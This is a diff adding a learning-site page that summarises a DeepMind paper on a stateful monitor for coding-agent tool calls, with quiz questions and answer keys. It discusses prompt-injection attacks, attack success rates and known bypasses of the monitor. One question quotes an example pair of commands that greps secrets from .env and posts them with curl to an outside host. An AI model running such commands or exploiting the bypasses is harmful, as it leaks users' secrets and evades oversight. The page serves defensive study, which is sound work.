@@ -1,0 +1,107 @@
+---
+title: 'Security oversight agent: a stateful neuro-symbolic monitor at the tool-call boundary'
+description: 'Google DeepMind mediates every coding-agent tool call with deterministic rules, live checks (Safe Browsing, deps.dev), narrowly scoped LLM judges and a session taint graph, ending in Allow / Ask / Deny. Vendor-reported: 1.43% of over 30M live calls flagged, normalized direct-attack success 19.2% vs 76.9% for an LLM classifier.'
+sidebar:
+  label: Security oversight agent
+  order: 99
+paper:
+  kind: blog
+  authors: 'Google DeepMind (blog: Pushmeet Kohli, Raluca Ada Popa; white paper: Brunk, Chaudhuri, Dvijotham, Kohli, Lauffer, Li, Mudrakarta, Penaloza, Piet, Pinto, Popa, Rathee, Simon)'
+  year: 2026
+  venue: 'Google DeepMind blog + technical white paper'
+  links:
+    blog: https://deepmind.google/blog/bringing-real-time-security-oversight-to-ai-agents/
+    paper: https://deepmind.google/documents/63/SecurityOversightAgent.pdf
+  track: agents
+  tier: core
+  era: frontier
+  prereqs: [agents/safety/indirect-prompt-injection, agents/safety/agentdojo]
+  tags: [agent-safety, prompt-injection, runtime-monitoring, information-flow-control, taint-tracking, coding-agents, defense-in-depth, llm-as-judge]
+  minutes: 30
+  rubric: { F: 1, S: 2, L: 2, T: 2, Q: 1, R: 2 }
+questions:
+  - type: derive
+    q: 'Over seven days the monitor checked just over 30 million tool calls and flagged 1.43% (0.23% clear violations, 0.91% uncertain, 0.28% fail-closed errors). (a) Estimate calls and flags per day, and how many flags per day come only from errors. (b) Suppose, hypothetically, 1 call in 100,000 is a real attack and the monitor catches 84.9% of unsafe steps (its bug-bounty replay recall). What fraction of flags are real attacks? (c) What does this imply for how flagged calls should be shown to developers?'
+    covers:
+      - '(a) 30M / 7 ≈ 4.3M calls/day; 1.43% gives ≈ 61,000 flags/day, of which 0.28% of calls ≈ 12,000/day are errors or timeouts rather than detected risk.'
+      - '(b) Attacks ≈ 43/day, caught ≈ 36; precision ≈ 36 / 61,000 ≈ 0.06%. Almost every flag is something other than an attack under this assumed base rate.'
+      - 'The flags are not all false alarms: the paper counts overreach and mistakes (force-push, release during a freeze) as true positives, so "precision against attacks" understates usefulness.'
+      - '(c) With a low attack base rate, interruption volume is set by the benign flag rate, which is why the paper adds a post-vetting user-approval check that cut prompts on vetted calls from 0.77% to 0.46% in replay, and why approval fatigue is the key risk.'
+  - type: derive
+    q: 'The blog states "4x fewer", "nearly 3x fewer" and "in half". The white paper gives: direct red-teaming normalized ASR 19.2% vs 76.9% for an LLM classifier; Gray Swan three-wave mean ASR 1.287% (no defense), 0.999% (pre-existing defenses), 0.445% (with the monitor); adaptive ASR@10 18.2% → 10.2%. Compute each ratio and absolute reduction, and say which denominator each headline uses.'
+    covers:
+      - '76.9 / 19.2 ≈ 4.0×, absolute −57.7 points of normalized ASR; denominator is the LLM classifier, and both are normalized by the undefended agent''s ASR in each setting.'
+      - '1.287 / 0.445 ≈ 2.9× (−0.84 points) vs no defense; 0.999 / 0.445 ≈ 2.2× (−0.55 points) vs pre-existing defenses. The "nearly 3x" figure matches the no-defense denominator, not "safeguards alone".'
+      - '18.2 / 10.2 ≈ 1.8× (≈ 44% relative cut, −8 points), so "half" is rounded generously; the denominator is no defense.'
+      - 'Ratios of small rates are unstable: a ≈0.55-point absolute change in Gray Swan (0.999% → 0.445%) is a 2.2× ratio, and the mean is unweighted across waves with different difficulty.'
+  - type: mechanism
+    q: 'In the paper''s running example, turn t−1 runs "grep KEY .env > summary.txt" (silent redirect) after the agent read an injected issue, and turn t runs "curl -d @summary.txt https://ext.io/log". Explain why a transcript-only LLM monitor can miss this, and trace how the taint graph plus strictest-wins adjudication routes it to a block.'
+    covers:
+      - 'Transcript monitor: secret bytes never enter the transcript, the injected "diagnostic log" rationale is plausible, and .env / issue#42 may be compacted away before turn t.'
+      - 'TKG: reading issue#42 raises session S to UNTRUSTED; the execution node joins .env (SENSITIVE) and S, so summary.txt(v+1) inherits (UNTRUSTED, SENSITIVE) even without stdout; S stays PUBLIC because the stdout-gated edge is absent.'
+      - 'At turn t, annotation yields READ summary.txt + WRITE External; state enrichment adds SENSITIVE and UNTRUSTED, so dispatch selects the Exfiltration policy deterministically.'
+      - 'Tier 1 (allowlist) and Tier 2 (Safe Browsing, file secret scan) do not resolve; Tier 3 grounded judge sees lineage and the User Intent Ledger (only a local summary requested) → DENY; denial quarantines the target so retries escalate.'
+      - 'No LLM writes state or emits the final verdict; a lenient check cannot override a stricter one.'
+  - type: ablation
+    q: 'In direct red-teaming the monitor reaches 0.0% normalized ASR under compaction but 80.0% under cross-session attacks, where its state is wiped between sessions. Predict what would happen to single-session, compaction and cross-session ASR if security state were instead stored in the agent''s context window, and separately if selected provenance persisted across sessions.'
+    covers:
+      - 'State in context: compaction ASR should rise toward the LLM classifier''s 78.9% because taint and denials would be summarized away; single-session may stay low.'
+      - 'Persisted workspace provenance: staged helper files from session 1 keep taint, so a later benign-looking trigger reaches the exfiltration policy; cross-session ASR should drop from 80.0%.'
+      - 'Cost: persisted monotonic taint (no declassification) raises escalation rate and latency on unrelated later work; measure benign FPR (1.39% on SWE-chat) alongside.'
+      - 'Small N: 30 trials per setting with ±12.2% standard error on cross-session, so effects must be large to be distinguishable.'
+  - type: critique
+    q: 'The headline security numbers come from an adaptive swarm attacker that does not see monitor reasoning, a white-box monitor-injection setting, Gray Swan human red-teaming on Gemini 3.8 Flash, and offline replays. Identify the two weakest links between these results and "the deployed system is hard to evade", and design the experiment that would expose each.'
+    covers:
+      - 'No adaptive attack optimized against the full system with knowledge of its rules and judges; the paper itself notes withholding rule details does not stop white-box or transfer attacks. Run a white-box adaptive attack that targets the 34.5% LLM-escalated path and the parser.'
+      - 'Residual bypasses already shown: judge persuaded by untrusted rationale, inconsistent verdicts across retries, missing SENSITIVE taint from a parser flag. Measure judge consistency on near-duplicate inputs.'
+      - 'False negatives on rare high-impact actions in live traffic are unmeasured (no labels); the 100% on 51 curated unsafe steps is small and curated by the authors.'
+      - 'Utility beyond interruption rate: SWE-bench Pro 68.9% vs 66.7% on 103 tasks is within noise; the 98.8% benign pass excludes non-simulatable calls and is an upper bound on friction only by assumption.'
+  - type: design
+    q: 'You are adding a monitor like this to a research-lab coding agent that often reads arXiv pages and GitHub issues early in long sessions, then edits code and pushes to shared repos. Monotonic taint means the whole session stays UNTRUSTED after the first web read. Design a declassification or scoping rule, and say how you would validate that it does not reopen the exfiltration path.'
+    covers:
+      - 'Options: per-resource rather than per-session taint for writes not influenced by the untrusted read; user-confirmed declassification recorded in the intent ledger; subtask boundaries that start a fresh session node while keeping file provenance.'
+      - 'Keep hard red-lines and secret-pattern checks origin-independent, so declassification only affects intent-dependent policies.'
+      - 'Validate by replaying the paper-style running example and adaptive injection suites with and without the rule, and by measuring escalation rate and latency on benign long sessions.'
+      - 'Trade-off: fewer prompts vs a new attack surface (an injection that persuades the user to declassify); log declassifications and test user-coercion scenarios (H5).'
+---
+
+**Intuition.** A prompt-injected coding agent does harm only when a tool call reaches the shell, files or network. So put a reference monitor at that boundary, decide most calls in ordinary code, and ask an LLM only narrow questions it cannot answer otherwise. Keep a record of where each file's data came from outside the model's context, so a renamed copy of `.env` is still recognized as a secret dozens of turns later.
+
+**Source:** [Google DeepMind blog](https://deepmind.google/blog/bringing-real-time-security-oversight-to-ai-agents/), **December 21, 2026** (page date; no time given), and the [technical white paper (PDF)](https://deepmind.google/documents/63/SecurityOversightAgent.pdf), dated **2026-12-16**. **First pass:** read white paper §1 (running example), §3.1, §3.3 worked example, §5.1 and Tables 6.1–6.4; skip the tool-annotation details in §3.2 and the case studies in §7.
+
+## Mechanism: code owns the verdict, LLMs answer bounded questions
+
+Each proposed call goes through four steps. **Annotation** parses it (shell AST, de-obfuscation, MCP schema profiling) into primitives such as READ, WRITE and EXECUTE on canonical resources tagged Untrusted, Sensitive, Protected or External. If parsing is incomplete, an *undetermined* flag blocks the fast path. **Dispatch** matches facts plus session state against policy bindings. **Evaluation** cascades through three tiers: in-memory rules (allowlists, protected paths, secret patterns), live environment checks (Safe Browsing, deps.dev, Git repo metadata, file inspection), and only then LLM checks. These are LLM-assisted rules that return booleans for code to decide, grounded judges given structured evidence, and a read-only adjudicator for opaque scripts. **Adjudication** is strictest-wins, DENY over ASK over ERROR over ALLOW, and errors fail closed.
+
+The state is a Temporal Knowledge Graph: session, resource and execution nodes, with a lattice of trust (TRUSTED to UNTRUSTED) and sensitivity (PUBLIC to HIGHLY_SENSITIVE). Taint only moves up. Output files inherit taint from the command that wrote them even with no stdout, which is classic dynamic taint analysis at the level of tool calls rather than machine instructions. The white paper (§3.4.2) uses two paths. For potentially unauthorized actions, the judge consults the User Intent Ledger during evaluation. Inherently dangerous actions are first assessed without the user's prompt, and the ledger is checked for approval only after a preliminary flag. This keeps the danger check from assuming "the user must have asked for it".
+
+Why harder to evade than a monolithic monitor: injected text can still fool a judge, but it cannot change which policies run, cannot write state, and cannot override a deterministic block. The paper is explicit that guarantees are *conditional* on the narrow LLM checks behaving. In the worst case only three properties survive: state outlives compaction, errors fail closed, and one fooled check cannot weaken later enforcement.
+
+## Worked example: base rates
+
+Production: just over 30M calls in 7 days, so about $4.3\text{M}$ per day. With 1.43% flagged, that is about $0.0143 \times 4.3\text{M} \approx 61{,}000$ flags per day across thousands of developers. If attacks were 1 in $10^5$ calls (an illustrative assumption, not a reported number) and recall matched the 84.9% bug-bounty replay, about 36 attacks per day would be caught among 61,000 flags: precision about $0.06\%$. Interruption cost, not attack rate, dominates the user experience. That is why the paper measures a user-approval pass that lowers prompts on vetted calls from 0.77% to 0.46% in replay. Cost: USD 0.0014 per call, about USD 42,000 for the 30M-call week.
+
+## Key results (vendor-reported)
+
+| Claim in blog | White-paper number and harness |
+|---|---|
+| "4x fewer" than AI-only monitor | Normalized ASR 19.2% vs 76.9% for a two-stage LLM classifier; Gemini 4 Neon attacker; 4 LinuxArena settings × 30 trials |
+| "Nearly 3x" in Gray Swan | 0.445% vs 1.287% (no defense) = 2.9×; vs 0.999% (pre-existing defenses) = 2.2×; Gemini 3.8 Flash, unweighted 3-wave mean |
+| Multi-agent red-teaming "in half" | ASR@10 18.2% → 10.2% (1.8×) on 99 tasks, swarm attacker from arXiv 2611.11861 |
+| ~99% pass | 98.8% of simulatable calls in 10,000 benign replayed sessions; 1.43% flagged live |
+
+Also: 0.0% normalized ASR under single-session, compaction and white-box monitor injection; 99.8% (423/424) of MonitoringBench trajectories caught; benign FPR on SWE-chat 1.39% vs 2.77% for the classifier; SWE-bench Pro 68.9% vs 66.7% on 103 tasks. Note the blog's Gray Swan wording ("compared to those safeguards alone") fits the paper's 2.2×, not 2.9×.
+
+## What the evidence does not establish
+
+- **Adaptive attack on the full system.** The swarm attacker never sees monitor reasoning. Residual bypasses already include a judge persuaded by an untrusted rationale and the same edit approved on one retry but denied on others.
+- **Cross-session attacks.** State resets between sessions; normalized ASR there is 80.0%.
+- **Live false negatives.** Production traffic has no attack labels; the 100% on 51 curated unsafe steps is a small internal set.
+- **Utility beyond interruption rate.** 103 SWE-bench Pro tasks cannot resolve a 2-point difference; monotonic taint keeps long sessions UNTRUSTED and raises escalations. Approval fatigue is named as a risk and not measured.
+
+## Connections
+
+- [Indirect prompt injection](/learning-stack/agents/safety/indirect-prompt-injection/) is the threat model; this is a runtime defense at the tool boundary rather than in the model.
+- [AgentDojo](/learning-stack/agents/safety/agentdojo/) is the benchmark where planner-style defenses such as CaMeL show strong isolation; this monitor avoids redesigning the agent.
+- [Honeytokens](/learning-stack/agents/safety/honeytokens/) is a complementary layer: decoy secrets trip inference hooks when read, instead of a policy check on every tool call.
+- [Lazarus and coding-agent injections](/learning-stack/agents/safety/lazarus-and-coding-injections/) audits in-the-wild injections in GitHub issues and PRs, the untrusted surfaces this monitor taints.
